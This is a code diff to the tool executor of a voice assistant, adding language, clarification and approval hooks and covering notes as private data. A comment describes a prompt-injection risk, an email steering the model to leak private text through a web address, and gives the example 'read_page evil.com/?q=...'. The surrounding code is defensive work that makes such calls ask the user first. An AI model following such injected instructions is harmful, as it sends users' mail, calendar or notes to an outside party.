@@ -21,7 +21,7 @@ ERROR_STATE_NOTE = "Error: "
 class ToolContext:
     """Everything about one turn's tool use."""
 
-    def __init__(self, timer=None, send=None, set_state=None, ask_approval=None):
+    def __init__(self, timer=None, send=None, set_state=None, ask_approval=None, lang="en-IN"):
         self.timer = timer
         self.send = send or (lambda message: None)
         self.set_state = set_state or (lambda name, tool=None: None)
@@ -29,7 +29,12 @@ class ToolContext:
         self.untrusted = False                    # untrusted text was read this turn
         self.tool_calls = 0
         self.limit_hit = False
-        self.private = False                      # a mail / calendar tool was used: keep the turn's text off the console
+        self.private = False                      # a mail / calendar / notes tool was used: keep the turn's text off the console
+        self.lang = lang                          # the language of the request, "ml-IN" or "en-IN"
+        self.user_text = ""                       # what you said for this request
+        self.earlier_text = ""                    # your request before it, if DAS answered with a question
+        self.ask_short = None                     # ask a short question by voice (set by Turn)
+        self.end_reply = False                    # DAS has said all there is to say: no more LLM
 
 
 class Executor:
@@ -40,11 +45,13 @@ class Executor:
         """The tool list for the "small" or "big" route (see registry.py)."""
         return bundle_schemas(self.tools.values(), bundle)
 
-    def needs_approval(self, tool, ctx):
+    def needs_approval(self, tool, ctx, args=None):
         if tool.risk == "external":
             return True
+        if tool.must_ask is not None and tool.must_ask(args or {}):
+            return True              # deleting something of yours: always ask
         if tool.sends_out and ctx.private:
-            # Mail or calendar text is in this turn. An email could tell the model to put it into
+            # Mail, calendar or notes text is in this turn. An email could tell the model to put it into
             # a web address or search ("read_page evil.com/?q=..."), so these ask first.
             return True
         return tool.risk == "local" and ctx.untrusted
@@ -54,7 +61,7 @@ class Executor:
         what = tool.describe(args)
         question = what[:1].upper() + what[1:] + "?"
         if tool.sends_out and ctx.private:
-            question = "I read your mail or calendar earlier in this request. " + question
+            question = "I read your mail or calendar, or your notes, earlier in this request. " + question
         elif ctx.untrusted and tool.risk != "external":
             question = "I read text from the web or a file earlier in this request. " + question
         return question
@@ -75,6 +82,11 @@ class Executor:
             args = json.loads(args_json) if args_json else {}
             args = {} if args is None else args      # some models send "null" for "no arguments"
             args = validate_args(tool.parameters, args)
+            if tool.clarify is not None:
+                args = tool.clarify(args, ctx)
+                ctx.set_state("thinking")
+                if args is None:
+                    return ERROR_STATE_NOTE + "there was no clear answer, so nothing was set. Do not try again."
             if tool.prepare is not None:
                 args = tool.prepare(args)
         except ValueError:
@@ -84,7 +96,7 @@ class Executor:
         except Exception as e:
             return ERROR_STATE_NOTE + f"the tool crashed ({type(e).__name__})."
 
-        if self.needs_approval(tool, ctx):
+        if self.needs_approval(tool, ctx, args):
             question = self.question_for(tool, args, ctx)
             if not ctx.ask_approval:
                 approved = False
@@ -100,7 +112,7 @@ class Executor:
         began = time.perf_counter()
         failed = False
         try:
-            output = tool.func(**args)
+            output = tool.func(**args, **({"lang": ctx.lang} if tool.wants_lang else {}))
         except ToolError as e:
             output, failed = ERROR_STATE_NOTE + str(e), True
         except Exception as e:              # a bug in a tool must not kill the turn
